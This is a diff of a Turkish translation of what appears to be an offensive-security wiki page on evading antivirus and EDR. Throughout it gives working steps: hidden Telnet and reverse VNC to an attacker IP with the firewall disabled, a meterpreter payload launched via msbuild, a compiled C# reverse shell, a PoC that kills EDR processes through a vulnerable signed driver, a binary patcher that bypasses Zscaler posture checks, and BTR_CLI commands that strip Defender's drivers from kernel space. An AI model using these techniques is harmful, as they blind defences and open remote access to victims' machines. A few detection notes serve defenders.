 {{#endref}}
 
-Bu da [@mariuszbit](https://twitter.com/mariuszbit) tarafından Evasion in Depth hakkında yapılan bir başka harika konuşma.
+Kaçınma konusunda Derinlemesine Savunma hakkında [@mariuszbit](https://twitter.com/mariuszbit)'in şu konuşması da harika.
 
 
 {{#ref}}
 https://www.youtube.com/watch?v=IbA7Ung39o4
 {{#endref}}
 
-## **Eski Teknikler**
+## <span class="translation-source-anchor" id="old-techniques"></span>**Eski Teknikler**
 
-### **Defender'ın hangi bölümleri kötü amaçlı bulduğunu kontrol etme**
+### <span class="translation-source-anchor" id="defenderın-hangi-bölümleri-kötü-amaçlı-bulduğunu-kontrol-etme"></span><span class="translation-source-anchor" id="check-which-parts-defender-finds-as-malicious"></span>**Defender'ın hangi bölümleri kötü amaçlı olarak algıladığını kontrol edin**
 
-[**ThreatCheck**](https://github.com/rasta-mouse/ThreatCheck) kullanarak, **Defender'ın hangi bölümü** kötü amaçlı bulduğunu **tespit edene kadar ikili dosyanın bölümlerini kaldırabilir** ve ilgili kısmı size ayırmasını sağlayabilirsiniz.\
-Aynı işi yapan bir diğer araç [**avred**](https://github.com/dobin/avred); hizmeti [**https://avred.r00ted.ch/**](https://avred.r00ted.ch/) adresinde açık web üzerinden sunuyor.
+[**ThreatCheck**](https://github.com/rasta-mouse/ThreatCheck)’i kullanarak, **ikili dosyanın bölümlerini** , **Defender’ın hangi bölümünü** kötü amaçlı olarak algıladığını bulana kadar kaldırabilir ve sizin için parçalara ayırabilirsiniz.\
+**Aynı işi yapan başka bir araç da** [**avred**](https://github.com/dobin/avred); hizmeti sunan açık web sürümü [**https://avred.r00ted.ch/**](https://avred.r00ted.ch/)
 
-### **Telnet Sunucusu**
+### <span class="translation-source-anchor" id="telnet-server"></span>**Telnet Sunucusu**
 
-Windows 10'a kadar tüm Windows sürümlerinde, yönetici olarak yükleyebileceğiniz bir **Telnet sunucusu** vardı. Bunu yapmak için:
+Windows 10'a kadar tüm Windows sürümlerinde yükleyebileceğiniz bir **Telnet sunucusu** bulunuyordu (yönetici olarak), bunu şöyle yapabilirsiniz:
 
 ```bash
 pkgmgr /iu:"TelnetServer" /quiet
 ```
 
-Sistem başlatıldığında **başlamasını** sağlayın ve şimdi **çalıştırın**:
+Sistem başlatıldığında **başlamasını** sağlayın ve şimdi **çalıştırın** :
 
 ```bash
 sc config TlntSVR start= auto obj= localsystem
 ```
 
-**Telnet portunu değiştir** (gizlilik) ve güvenlik duvarını devre dışı bırak:
+**Telnet bağlantı noktasını değiştirin** (gizlenmek için) ve güvenlik duvarını devre dışı bırakın:
 
 ```
 tlntadmn config port=80
@@ -749,29 +749,29 @@ netsh advfirewall set allprofiles state off
 
 ### UltraVNC
 
-Buradan indirin: [http://www.uvnc.com/downloads/ultravnc.html](http://www.uvnc.com/downloads/ultravnc.html) (setup dosyası değil, bin indirmelerini istiyorsunuz)
+Şuradan indirin: [http://www.uvnc.com/downloads/ultravnc.html](http://www.uvnc.com/downloads/ultravnc.html) (kurulum dosyasını değil, bin dosyalarını indirin)
 
-**HOST ÜZERİNDE**: _**winvnc.exe**_ dosyasını çalıştırın ve sunucuyu yapılandırın:
+**ANA MAKİNEDE**: _**winvnc.exe**_ 'yi çalıştırın ve sunucuyu yapılandırın:
 
-- _Disable TrayIcon_ seçeneğini etkinleştirin
-- _VNC Password_ alanına bir parola belirleyin
-- _View-Only Password_ alanına bir parola belirleyin
+- _Tepsi simgesini devre dışı bırak_ seçeneğini etkinleştirin
+- _VNC Parolası_ alanına bir parola belirleyin
+- Parola belirleyin: _Yalnızca Görüntüleme Parolası_
 
-Ardından, _**winvnc.exe**_ binary dosyasını ve **yeni** oluşturulan _**UltraVNC.ini**_ dosyasını **victim** içine taşıyın
+Ardından, ikili dosyayı _**winvnc.exe**_ ve **yeni** oluşturulan _**UltraVNC.ini**_ dosyasını **kurbanın** içine taşıyın
 
-#### **Reverse connection**
+#### <span class="translation-source-anchor" id="reverse-connection"></span>**Ters bağlantı**
 
-**attacker**, reverse **VNC connection** yakalamaya hazır olması için kendi **host**'unda `vncviewer.exe -listen 5900` binary dosyasını **çalıştırmalıdır**. Ardından, **victim** içinde: winvnc daemon'ını `winvnc.exe -run` ile başlatın ve `winwnc.exe [-autoreconnect] -connect <attacker_ip>::5900` komutunu çalıştırın
+**Saldırgan** kendi **ana makinesinde** `vncviewer.exe -listen 5900` ikilisini **çalıştırmalıdır** ; böylece ters bir **VNC bağlantısını** yakalamaya **hazır** . Ardından, **kurbanın** makinesinde: winvnc arka plan programını `winvnc.exe -run` ile başlatın ve çalıştırın `winwnc.exe [-autoreconnect] -connect <attacker_ip>::5900`
 
-**UYARI:** Gizliliği korumak için bazı şeyleri yapmamalısınız
+**UYARI:** Gizliliği korumak için birkaç şey yapmamalısınız
 
-- Zaten çalışıyorsa `winvnc`'i başlatmayın; yoksa bir [popup](https://i.imgur.com/1SROTTl.png) tetiklersiniz. `tasklist | findstr winvnc` ile çalışıp çalışmadığını kontrol edin
-- Aynı dizinde `UltraVNC.ini` olmadan `winvnc`'i başlatmayın; yoksa [yapılandırma penceresi](https://i.imgur.com/rfMQWcf.png) açılır
-- Yardım için `winvnc -h` komutunu çalıştırmayın; yoksa bir [popup](https://i.imgur.com/oc18wcu.png) tetiklersiniz
+- `winvnc` zaten çalışıyorsa başlatmayın; aksi halde bir [açılır pencere](https://i.imgur.com/1SROTTl.png) tetiklenir. Çalışıp çalışmadığını `tasklist | findstr winvnc` komutuyla kontrol edin
+- Aynı dizinde `UltraVNC.ini` dosyası olmadan `winvnc` başlatmayın; aksi halde [yapılandırma penceresi](https://i.imgur.com/rfMQWcf.png) açılır
+- Yardım için `winvnc -h` komutunu çalıştırmayın; aksi halde bir [açılır pencere](https://i.imgur.com/oc18wcu.png) tetiklenir
 
 ### GreatSCT
 
-Buradan indirin: [https://github.com/GreatSCT/GreatSCT](https://github.com/GreatSCT/GreatSCT)
+Şuradan indirin: [https://github.com/GreatSCT/GreatSCT](https://github.com/GreatSCT/GreatSCT)
 
 ```
 git clone https://github.com/GreatSCT/GreatSCT.git
@@ -793,19 +793,19 @@ generate #payload is the default name
 #This will generate a meterpreter xml and a rcc file for msfconsole
 ```
 
-Şimdi **lister'ı başlatın** `msfconsole -r file.rc` ile ve **xml payload**'ı şu komutla **çalıştırın**:
+Şimdi `msfconsole -r file.rc` ile **dinleyiciyi başlatın** ve **XML yükünü** şu komutla **çalıştırın** :
 
 ```
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe payload.xml
 ```
 
-**Mevcut Defender işlemi çok hızlı sonlandıracaktır.**
+**Güncel Defender işlemi çok hızlı bir şekilde sonlandıracaktır.**
 
-### Kendi reverse shell’imizi derleme
+### <span class="translation-source-anchor" id="kendi-reverse-shellimizi-derleme"></span><span class="translation-source-anchor" id="compiling-our-own-reverse-shell"></span>Kendi ters kabuğumuzu derleme
 
 https://medium.com/@Bank_Security/undetectable-c-c-reverse-shells-fab4c0ec4f15
 
-#### İlk C# Revershell
+#### <span class="translation-source-anchor" id="ilk-c-revershell"></span><span class="translation-source-anchor" id="first-c-revershell"></span>İlk C# ters kabuk
 
 Şununla derleyin:
 
@@ -813,7 +813,7 @@ https://medium.com/@Bank_Security/undetectable-c-c-reverse-shells-fab4c0ec4f15
 c:\windows\Microsoft.NET\Framework\v4.0.30319\csc.exe /t:exe /out:back2.exe C:\Users\Public\Documents\Back1.cs.txt
 ```
 
-Şununla kullan:
+Şununla kullanın:
 
 ```
 back.exe <ATTACKER_IP> <PORT>
@@ -892,7 +892,7 @@ namespace ConnectBack
 }
 ```
 
-### C# derleyicisini kullanma
+### <span class="translation-source-anchor" id="c-using-compiler"></span>C# derleyicisini kullanma
 
 ```
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\Microsoft.Workflow.Compiler.exe REV.txt.txt REV.shell.txt
@@ -917,7 +917,7 @@ powershell -command "& { (New-Object Net.WebClient).DownloadFile('https://gist.g
 https://gist.github.com/BankSecurity/469ac5f9944ed1b8c39129dc0037bb8f
 {{#endref}}
 
-C# obfuscator listesi: [https://github.com/NotPrab/.NET-Obfuscator](https://github.com/NotPrab/.NET-Obfuscator)
+C# karartıcıları listesi: [https://github.com/NotPrab/.NET-Obfuscator](https://github.com/NotPrab/.NET-Obfuscator)
 
 ### C++
 
@@ -934,11 +934,11 @@ i686-w64-mingw32-g++ prometheus.cpp -o prometheus.exe -lws2_32 -s -ffunction-sec
 - [http://www.labofapenetrationtester.com/2016/05/practical-use-of-javascript-and-com-for-pentesting.html](http://www.labofapenetrationtester.com/2016/05/practical-use-of-javascript-and-com-for-pentesting.html)
 - [http://niiconsulting.com/checkmate/2018/06/bypassing-detection-for-a-reverse-meterpreter-shell/](http://niiconsulting.com/checkmate/2018/06/bypassing-detection-for-a-reverse-meterpreter-shell/)
 
-### Injector oluşturmak için python kullanımı örneği:
+### <span class="translation-source-anchor" id="injector-oluşturmak-için-python-kullanımı-örneği"></span><span class="translation-source-anchor" id="using-python-for-build-injectors-example"></span>Derleme enjeksiyonları için Python kullanma örneği:
 
 - [https://github.com/cocomelonc/peekaboo](https://github.com/cocomelonc/peekaboo)
 
-### Diğer araçlar
+### <span class="translation-source-anchor" id="other-tools"></span>Diğer araçlar
 
 ```bash
 # Veil Framework:
@@ -965,30 +965,30 @@ https://github.com/TheWover/donut
 https://github.com/praetorian-code/vulcan
 ```
 
-### Daha Fazla
+### <span class="translation-source-anchor" id="more"></span>Daha fazla
 
 - [https://github.com/Seabreg/Xeexe-TopAntivirusEvasion](https://github.com/Seabreg/Xeexe-TopAntivirusEvasion)
 
-## Kendi Savunmasız Sürücünü Getir (BYOVD) – Kernel Alanından AV/EDR'yi Devre Dışı Bırakma
+## <span class="translation-source-anchor" id="kendi-savunmasız-sürücünü-getir-byovd--kernel-alanından-avedryi-devre-dışı-bırakma"></span><span class="translation-source-anchor" id="bring-your-own-vulnerable-driver-byovd--killing-avedr-from-kernel-space"></span>Kendi Güvenlik Açığı Bulunan Sürücünüzü Getirin (BYOVD) – Çekirdek Alanından AV/EDR’yi Devre Dışı Bırakma
 
-Storm-2603, ransomware bırakmadan önce endpoint korumalarını devre dışı bırakmak için **Antivirus Terminator** olarak bilinen küçük bir konsol aracı kullandı. Araç, **kendi savunmasız ama *imzalı* sürücüsünü** beraberinde getiriyor ve Protected-Process-Light (PPL) AV hizmetlerinin bile engelleyemediği ayrıcalıklı kernel işlemlerini gerçekleştirmek için bu sürücüden yararlanıyor.<sup>[[12]](#references)</sup>
+Storm-2603, fidye yazılımını bırakmadan önce uç nokta korumalarını devre dışı bırakmak için **Antivirus Terminator** olarak bilinen küçük bir konsol yardımcı programından yararlandı. Araç, **kendine ait güvenlik açığı bulunan ancak *imzalı* bir sürücü** getiriyor ve bu sürücüyü, Korunan İşlem Hafif (PPL) AV hizmetlerinin bile engelleyemediği ayrıcalıklı çekirdek işlemlerini gerçekleştirmek için kötüye kullanıyor.<sup>[[12]](#references)</sup>
 
 Önemli çıkarımlar
-1. **İmzalı sürücü**: Diske yazılan dosya `ServiceMouse.sys`, ancak ikili dosya Antiy Labs'ın “System In-Depth Analysis Toolkit” paketindeki yasal olarak imzalanmış `AToolsKrnl64.sys` sürücüsüdür. Sürücü geçerli bir Microsoft imzası taşıdığından Driver-Signature-Enforcement (DSE) etkin olsa bile yüklenir.
-2. **Hizmet kurulumu**:
+1. **İmzalı sürücü**: Diske bırakılan dosya `ServiceMouse.sys` olsa da ikili dosya, Antiy Labs’ın “System In-Depth Analysis Toolkit” ürünündeki yasal olarak imzalanmış `AToolsKrnl64.sys` sürücüsüdür. Sürücü geçerli bir Microsoft imzası taşıdığından, Sürücü İmza Zorlaması (DSE) etkin olsa bile yüklenir.
+2. **Hizmet yükleme**:
    ```powershell
    sc create ServiceMouse type= kernel binPath= "C:\Windows\System32\drivers\ServiceMouse.sys"
    sc start  ServiceMouse
    ```
-   İlk satır driver'ı **kernel service** olarak kaydeder, ikinci satır ise onu başlatarak `\\.\ServiceMouse` öğesini user land'den erişilebilir hâle getirir.
-3. **Driver tarafından sunulan IOCTL'ler**
-   | IOCTL code | Capability                              |
+   İlk satır sürücüyü **çekirdek hizmeti** olarak kaydeder, ikinci satır ise onu başlatarak `\\.\ServiceMouse` yoluna kullanıcı alanından erişilebilmesini sağlar.
+3. **Sürücünün sunduğu IOCTL’ler**
+   | IOCTL kodu | Yetenek                              |
    |-----------:|-----------------------------------------|
-   | `0x99000050` | PID ile rastgele bir process'i sonlandırma (Defender/EDR servislerini sonlandırmak için kullanılır) |
+   | `0x99000050` | PID ile rastgele bir işlemi sonlandırma (Defender/EDR hizmetlerini kapatmak için kullanılır) |
    | `0x990000D0` | Diskteki rastgele bir dosyayı silme |
-   | `0x990001D0` | Driver'ı unload etme ve servisi kaldırma |
+   | `0x990001D0` | Sürücüyü kaldırma ve hizmeti silme |
 
-   Minimal C proof-of-concept:
+   Minimal C kavram kanıtlama örneği:
    ```c
    #include <windows.h>
    
@@ -1000,30 +1000,30 @@ Storm-2603, ransomware bırakmadan önce endpoint korumalarını devre dışı b
        return 0;
    }
    ```
-4. **Neden işe yarıyor**: BYOVD, user-mode korumalarını tamamen atlar; kernel'de çalışan kod, PPL/PP, ELAM veya diğer hardening özelliklerinden bağımsız olarak *protected* süreçleri açabilir, sonlandırabilir veya kernel nesnelerini kurcalayabilir.
+4. **Neden işe yarıyor**: BYOVD, kullanıcı modu korumalarını tamamen atlar; çekirdekte çalışan kod, PPL/PP, ELAM veya diğer güçlendirme özelliklerinden bağımsız olarak *korunan* işlemleri açabilir, sonlandırabilir ya da çekirdek nesnelerine müdahale edebilir.
 
-Tespit / Azaltma
-• Windows'un `AToolsKrnl64.sys` dosyasını yüklemeyi reddetmesi için Microsoft'un güvenlik açığı bulunan sürücü engelleme listesini (`HVCI`, `Smart App Control`) etkinleştirin.
-• Yeni *kernel* hizmetlerinin oluşturulmasını izleyin ve bir sürücü world-writable bir dizinden yüklendiğinde veya allow-list'te bulunmadığında uyarı verin.
-• Özel cihaz nesnelerine yönelik user-mode tanıtıcılarını ve ardından gelen şüpheli `DeviceIoControl` çağrılarını izleyin.
+Algılama / Azaltma
+• Microsoft’un güvenlik açığı bulunan sürücü engelleme listesini etkinleştirin (`HVCI`, `Smart App Control`); böylece Windows `AToolsKrnl64.sys` dosyasını yüklemeyi reddeder.
+• Yeni *çekirdek* hizmetlerinin oluşturulmasını izleyin; dünya tarafından yazılabilir bir dizinden yüklenen veya izin verilenler listesinde bulunmayan bir sürücü için uyarı oluşturun.
+•  Özel aygıt nesnelerine yönelik kullanıcı modu tanıtıcılarını ve ardından gelen şüpheli `DeviceIoControl` çağrılarını izleyin.
 
-### Diskteki Binary'leri Yamayarak Zscaler Client Connector Posture Kontrollerini Atlatma
+### <span class="translation-source-anchor" id="diskteki-binaryleri-yamayarak-zscaler-client-connector-posture-kontrollerini-atlatma"></span><span class="translation-source-anchor" id="bypassing-zscaler-client-connector-posture-checks-via-on-disk-binary-patching"></span>Diskteki İkili Dosyayı Yamayarak Zscaler Client Connector’ın Duruş Denetimlerini Atlatma
 
-Zscaler **Client Connector**, cihaz posture kurallarını yerel olarak uygular ve sonuçları diğer bileşenlere iletmek için Windows RPC'ye güvenir. İki zayıf tasarım tercihi, tam bir bypass'ı mümkün kılar:
+Zscaler’ın **Client Connector** uygulaması, cihaz duruşu kurallarını yerel olarak uygular ve sonuçları diğer bileşenlere iletmek için Windows RPC’ye güvenir. İki zayıf tasarım tercihi, tam bir atlatmayı mümkün kılar:
 
-1. Posture değerlendirmesi **tamamen istemci tarafında** gerçekleşir (sunucuya bir boolean gönderilir).
-2. Dahili RPC uç noktaları, yalnızca bağlanan executable'ın (WinVerifyTrust aracılığıyla) **Zscaler tarafından imzalanmış** olduğunu doğrular.<sup>[[11]](#references)</sup>
+1. Duruş değerlendirmesi **tamamen istemci tarafında** gerçekleşir (sunucuya bir boole değeri gönderilir).
+2. Dahili RPC uç noktaları yalnızca bağlanan yürütülebilir dosyanın **Zscaler tarafından imzalandığını** doğrular (`WinVerifyTrust` aracılığıyla).<sup>[[11]](#references)</sup>
 
-**Diskteki dört imzalı binary yamalanarak** her iki mekanizma da etkisiz hâle getirilebilir:
+**İmzalı dört ikili dosya diskte yamalanarak** her iki mekanizma da etkisiz hâle getirilebilir:
 
-| Binary | Yamalanan özgün mantık | Sonuç |
+| İkili dosya | Yamalanan özgün mantık | Sonuç |
 |--------|------------------------|---------|
-| `ZSATrayManager.exe` | `devicePostureCheck() → return 0/1` | Her zaman `1` döndürür; böylece tüm kontroller uyumlu olur |
-| `ZSAService.exe` | `WinVerifyTrust`'e dolaylı çağrı | NOP-ed ⇒ imzasız olanlar da dahil, tüm süreçler RPC pipe'larına bağlanabilir |
-| `ZSATrayHelper.dll` | `verifyZSAServiceFileSignature()` | `mov eax,1 ; ret` ile değiştirilir |
-| `ZSATunnel.exe` | Tüneldeki bütünlük kontrolleri | Kısa devre edilir |
+| `ZSATrayManager.exe` | `devicePostureCheck() → return 0/1` | Her denetimin uyumlu olduğunu belirtmek için daima `1` döndürür |
+| `ZSAService.exe` | `WinVerifyTrust` işlevine dolaylı çağrı | NOP ile etkisizleştirildi ⇒ her işlem (imzasız olanlar dâhil) RPC kanallarına bağlanabilir |
+| `ZSATrayHelper.dll` | `verifyZSAServiceFileSignature()` | `mov eax,1 ; ret` ile değiştirildi |
+| `ZSATunnel.exe` | Tüneldeki bütünlük denetimleri | Kısa devre edildi |
 
-Minimal patcher alıntısı:
+Yama aracından kısa bir örnek:
 
 ```python
 pattern = bytes.fromhex("44 89 AC 24 80 02 00 00")
@@ -1039,21 +1039,21 @@ with open("ZSATrayManager.exe", "r+b") as f:
         f.write(replacement)
 ```
 
-Orijinal dosyaları değiştirdikten ve hizmet yığınını yeniden başlattıktan sonra:
+Özgün dosyalar değiştirildikten ve hizmet yığını yeniden başlatıldıktan sonra:
 
-* **Tüm** duruş kontrolleri **yeşil/uyumlu** görünür.
+* Duruş denetimlerinin **tamamı** **yeşil/uyumlu** görünür.
 * İmzasız veya değiştirilmiş ikili dosyalar, adlandırılmış kanal RPC uç noktalarını açabilir (ör. `\\RPC Control\\ZSATrayManager_talk_to_me`).
-* Ele geçirilmiş ana bilgisayar, Zscaler politikalarında tanımlanan iç ağa kısıtlamasız erişim kazanır.
+* Ele geçirilmiş ana makine, Zscaler ilkelerinde tanımlanan iç ağa kısıtlamasız erişim kazanır.
 
-Bu vaka çalışması, tamamen istemci tarafındaki güven kararlarının ve basit imza denetimlerinin birkaç baytlık yamayla nasıl aşılabileceğini gösteriyor.
+Bu vaka incelemesi, yalnızca istemci tarafında alınan güven kararlarının ve basit imza denetimlerinin birkaç baytlık yamayla nasıl aşılabileceğini gösteriyor.
 
-## Microsoft Defender `BTR.sys` güvenilir işlevselliğinin kötüye kullanımı
+## <span class="translation-source-anchor" id="microsoft-defender-btrsys-güvenilir-işlevselliğinin-kötüye-kullanımı"></span><span class="translation-source-anchor" id="microsoft-defender-btrsys-trusted-functionality-abuse"></span>Microsoft Defender `BTR.sys` güvenilir işlevselliğinin kötüye kullanılması
 
-Defender'ın **Boot-Time Removal** sürücüsü, klasik BYOVD'ye yararlı bir karşı örnektir. `BTR.sys`, bellek bozulması hatası ve IOCTL arayüzü olmayan, Microsoft tarafından imzalanmış meşru bir düzeltme bileşenidir; yönetici erişimi ve `SeLoadDriverPrivilege` elde ettikten sonra operatör, bunun yerine özel düzeltme işlemini taklit ederek amaçlanan Ring-0 dosya/kayıt defteri işlemlerini gerçekleştirebilir. Bu, **ele geçirilme sonrası AV/EDR etkisizleştirme aracı olup initial access veya privilege escalation değildir** ve sürücü, dikkat çeken bir üçüncü taraf sürücüyü içe aktarmak yerine hedefin kendi `MpEngine.dll` dosyasındaki `BOOTTIMETOOL` kaynağından çıkarılabilir.<sup>[[36]](#references)</sup>
+Defender'ın **Önyükleme Sırasında Kaldırma** sürücüsü, klasik BYOVD'ye yararlı bir karşı örnektir. `BTR.sys`, bellek bozulması hatası ve IOCTL arayüzü olmayan, Microsoft tarafından imzalanmış meşru bir düzeltme bileşenidir; yönetici erişimi ve `SeLoadDriverPrivilege` ayrıcalığı elde edildikten sonra bir operatör, bunun yerine sürücünün özel düzeltme işlemini taklit ederek tasarlanmış Ring-0 dosya/kayıt defteri işlemlerini gerçekleştirebilir. Bu, **ilk erişim veya ayrıcalık yükseltme değil, ihlal sonrası AV/EDR etkisizleştirme yöntemidir**; ayrıca dikkat çeken bir üçüncü taraf sürücüyü sisteme aktarmak yerine sürücü, hedefin kendi `MpEngine.dll` dosyasındaki `BOOTTIMETOOL` kaynağından çıkarılabilir.<sup>[[36]](#references)</sup>
 
-### Tek kullanımlık sürücünün hazırlanması
+### <span class="translation-source-anchor" id="staging-the-one-shot-driver"></span>Tek kullanımlık sürücünün hazırlanması
 
-Defender normalde kaynağı rastgele bir `[a-z]{8}.sys` dosyası olarak bırakır ve benzer adlı bir kernel hizmeti kaydeder. `DriverEntry`, hizmetin `Args` değerini okur, başvurulan NTFS ADS'yi açar, eylem listesinin şifresini çözüp doğrular, geri bildirim yazar ve başarılı yürütmenin ardından `0xC0000056` (`STATUS_DELETE_PENDING`) döndürerek sürücünün bellekte kalmak yerine yüklemesinin kaldırılmasını sağlar. Taklit edilmiş bir hizmet aşağıdaki karakteristik değerlere sahiptir.<sup>[[36]](#references)[[37]](#references)</sup>
+Defender genellikle kaynağı rastgele adlandırılmış bir `[a-z]{8}.sys` dosyası olarak bırakır ve benzer ad taşıyan bir çekirdek hizmeti kaydeder. `DriverEntry`, hizmetin `Args` değerini okur, belirtilen NTFS ADS'yi açar, eylem listesinin şifresini çözer ve doğrular, geri bildirim yazar ve başarılı yürütmenin ardından `0xC0000056` (`STATUS_DELETE_PENDING`) döndürerek sürücünün bellekte kalmak yerine kaldırılmasını sağlar. Sahte bir hizmetin aşağıdaki karakteristik değerleri vardır.<sup>[[36]](#references)[[37]](#references)</sup>
 
 ```text
 Type         = 1
@@ -1064,24 +1064,24 @@ Group        = Boot Bus Extender
 Args         = C:\Windows\System32\drivers\<random>.sys:changelist
 ```
 
-`:changelist` akışı, RC4 ile şifrelenmiş tek bir blob içerir. Analiz edilen derlemeler sabit 256 baytlık bir anahtarı yeniden kullandığından, şifreleme bir yetkilendirme sınırı değildir. Geçerli bir düz metin; 24 baytlık genel bir başlık (`Magic=0xFEE1DEAD`, `Version=2`, `PayloadOffset=0x10`, başlık CRC’si ve payload’dan türetilen bir işlem kimliği), ardından null ile sonlandırılmış bir UTF-16 geri bildirim yolu ve istenen sayıda öğe içerir. Her öğe, eyleme özgü verilerin izlediği 16 baytlık bir başlığa (`DataSize`, `Action`, `HeaderCRC`, `DataCRC`) sahiptir ve bu veriler **tam olarak dört NUL baytıyla** sonlanır. Her başlık/veri bölgesi; polinom `0xEDB88320`, başlangıç durumu `0xFFFFFFFF` ve **son XOR olmadan** (`~CRC32`) CRC-32 ile bağımsız olarak denetlenir; CRC durumu her bölge için sıfırlanır.<sup>[[36]](#references)[[37]](#references)</sup>
+`:changelist` akışı, RC4 ile şifrelenmiş tek bir blob içerir. İncelenen derlemelerde sabit 256 baytlık bir anahtar kullanılır; dolayısıyla şifreleme bir yetkilendirme sınırı oluşturmaz. Geçerli bir düz metin; 24 baytlık genel bir başlıktan (`Magic=0xFEE1DEAD`, `Version=2`, `PayloadOffset=0x10`, başlık CRC'si ve yükten türetilen bir işlem kimliği) sonra, boş karakterle sonlandırılmış bir UTF-16 geri bildirim yolu ve istenen sayıda öğe içerir. Her öğe, 16 baytlık bir başlık (`DataSize`, `Action`, `HeaderCRC`, `DataCRC`) ve **tam olarak dört NUL baytıyla** biten eyleme özgü verilerden oluşur. Her başlık/veri bölgesi, `0xEDB88320` CRC-32 polinomu, `0xFFFFFFFF` başlangıç durumu ve **son XOR işlemi olmadan** (`~CRC32`) ayrı ayrı denetlenir; her bölge için CRC durumu sıfırlanır.<sup>[[36]](#references)[[37]](#references)</sup>
 
-Kabul edilen eylem kimlikleri, bu kernel primitive’lerini açığa çıkarır.<sup>[[36]](#references)[[37]](#references)</sup>
+Kabul edilen eylem kimlikleri aşağıdaki çekirdek ilkellerini açığa çıkarır.<sup>[[36]](#references)[[37]](#references)</sup>
 
-| ID | Öğe verisi | Sonuç |
+| Kimlik | Öğe verisi | Sonuç |
 | --- | --- | --- |
-| 1 | `[UTF-16 path]` | Kilitli bir dosya da dahil olmak üzere bir dosyayı siler |
+| 1 | `[UTF-16 path]` | Kilitli dosyalar da dahil olmak üzere bir dosyayı siler |
 | 2 | `[UTF-16 path]` | Boş bir dizini kaldırır |
-| 3 | `[Flags][source][destination]` | Bir dosyayı saldırganın seçtiği korumalı bir yola taşır; boş hedef, silme anlamına gelir |
-| 4 | `[Flags][key path]` | Bir registry anahtarını özyinelemeli olarak siler |
-| 5 | `[Flags][key path + "\\" + value]` | Bir registry değerini siler |
-| 6 | `[Flags][type][size][key path + "\\" + value][data]` | Bir registry değeri oluşturur/günceller ve eksik anahtar yollarını oluşturur |
+| 3 | `[Flags][source][destination]` | Bir dosyayı saldırganın seçtiği korumalı bir yola taşır; hedef boşsa siler |
+| 4 | `[Flags][key path]` | Bir kayıt defteri anahtarını özyinelemeli olarak siler |
+| 5 | `[Flags][key path + "\\" + value]` | Bir kayıt defteri değerini siler |
+| 6 | `[Flags][type][size][key path + "\\" + value][data]` | Bir kayıt defteri değeri oluşturur/günceller ve eksik anahtar yollarını oluşturur |
 
-5 ve 6 numaralı eylemlerde, kabloda kullanılan anahtar/değer ayırıcısı **art arda gelen iki ters eğik çizgidir**; geleneksel biçimde yazılmış bir yol doğru şekilde bölünmez. Geri bildirim dosyası çoğunlukla isteği yansıtır, ancak her öğenin ilk dört veri baytı, sonuçta oluşan `NTSTATUS` değerine dönüşür. Önde gelen bir flags alanı olmayan 1 ve 2 numaralı eylemlerde BTR, bu duruma yer açmak için yolu sondaki dört ayrılmış bayta kaydırır.<sup>[[36]](#references)</sup>
+5\. ve 6. eylemlerde, kablo üzerindeki anahtar/değer ayıracı **art arda gelen iki ters eğik çizgidir**; alışılmış biçimde yazılmış bir yol doğru şekilde ayrıştırılmaz. Geri bildirim dosyası büyük ölçüde isteği yansıtır, ancak her öğenin ilk dört veri baytı, elde edilen `NTSTATUS` değerine dönüşür. Başında bayrak alanı bulunmayan 1. ve 2. eylemlerde BTR, bu durum koduna yer açmak için yolu dört ayrılmış sondaki bayta kaydırır.<sup>[[36]](#references)</sup>
 
-### `BTR_CLI` iş akışı ve erken önyükleme aralığı
+### <span class="translation-source-anchor" id="btr_cli-iş-akışı-ve-erken-önyükleme-aralığı"></span><span class="translation-source-anchor" id="btr_cli-workflow-and-early-boot-window"></span>`BTR_CLI` iş akışı ve erken önyükleme penceresi
 
-[`BTR_CLI`](https://github.com/Dump-GUY/BTR_CLI) zincirin tamamını uygular: yerel Defender’dan `BTR.sys` dosyasını çıkarır, `<random>.sys:changelist` ve bir geri bildirim akışı oluşturur, zincirlenmiş eylemleri serileştirir/sağlama toplamlarını hesaplar/şifreler, service registry anahtarını doğrudan oluşturur ve `-trigger now` için `NtLoadDriver` çağırır ya da `-trigger boot` için bunu system-start driver olarak bırakır. Registry’yi doğrudan hazırlamak, normal SCM `CreateServiceW` yolunu atlar ve bu nedenle service-install Event ID 7045 kaydı oluşturmaz. Boot-triggered kalıntılar daha sonra `BTR_CLI.exe -cleanup <service_name>` ile kaldırılabilir.<sup>[[36]](#references)[[37]](#references)</sup>
+[`BTR_CLI`](https://github.com/Dump-GUY/BTR_CLI), zincirin tamamını uygular: yerel Defender'dan `BTR.sys` dosyasını çıkarır, `<random>.sys:changelist` ve bir geri bildirim akışı oluşturur, zincirleme eylemleri serileştirir, sağlama toplamlarını hesaplar ve şifreler, hizmet kayıt defteri anahtarını doğrudan oluşturur, ardından `NtLoadDriver` çağrısını `-trigger now` için yapar veya `-trigger boot` için bunu sistem başlangıcında çalışan bir sürücü olarak bırakır. Kayıt defterini doğrudan hazırlamak, normal SCM `CreateServiceW` yolunu atlar ve bu nedenle hizmet yükleme Olay Kimliği 7045'i **oluşturmaz** . Önyükleme sırasında tetiklenen yapıtlar daha sonra `BTR_CLI.exe -cleanup <service_name>`.<sup>[[36]](#references)[[37]](#references)</sup> ile kaldırılabilir
 
 ```powershell
 # Runtime: remove protected security-service registrations from Ring 0
@@ -1091,37 +1091,37 @@ BTR_CLI.exe -chain -item "4|HKLM\SYSTEM\CurrentControlSet\Services\WdFilter" -it
 BTR_CLI.exe -a 1 -s "C:\Windows\System32\drivers\wd\WdFilter.sys" -trigger boot
 ```
 
-`Start=0` kullanılamaz; çünkü depolama yığını ve `SystemRoot` bağlantısı hazır olmadan önce BTR, `DriverEntry` içinden dosya G/Ç işlemleri gerçekleştirir. Bunun yerine yüksek öncelikli `Boot Bus Extender` grubuyla `Start=1` kullanıldığında, işlem Phase 1'de gerçekleşir: NTFS kullanılabilir durumdadır, ancak sistem başlangıcında çalışan birçok güvenlik sürücüsü ve kullanıcı modundaki EDR hizmeti henüz başlatılmamıştır. `WdFilter` gibi önyükleme başlangıç filtreleri zaten yüklenmiş olabilir; ancak BTR, sonraki başlangıçtan önce ikili dosyalarını veya hizmet yapılandırmalarını kaldırabilir ve SCM bunları başlatmadan önce hizmet yürütülebilir dosyalarını silebilir. BTR, önyükleme başlangıcı değerlendirmesinden sonra çalıştığı ve geçerli bir Microsoft imzası taşıdığı için ELAM bu açığı kapatmaz.<sup>[[36]](#references)</sup>
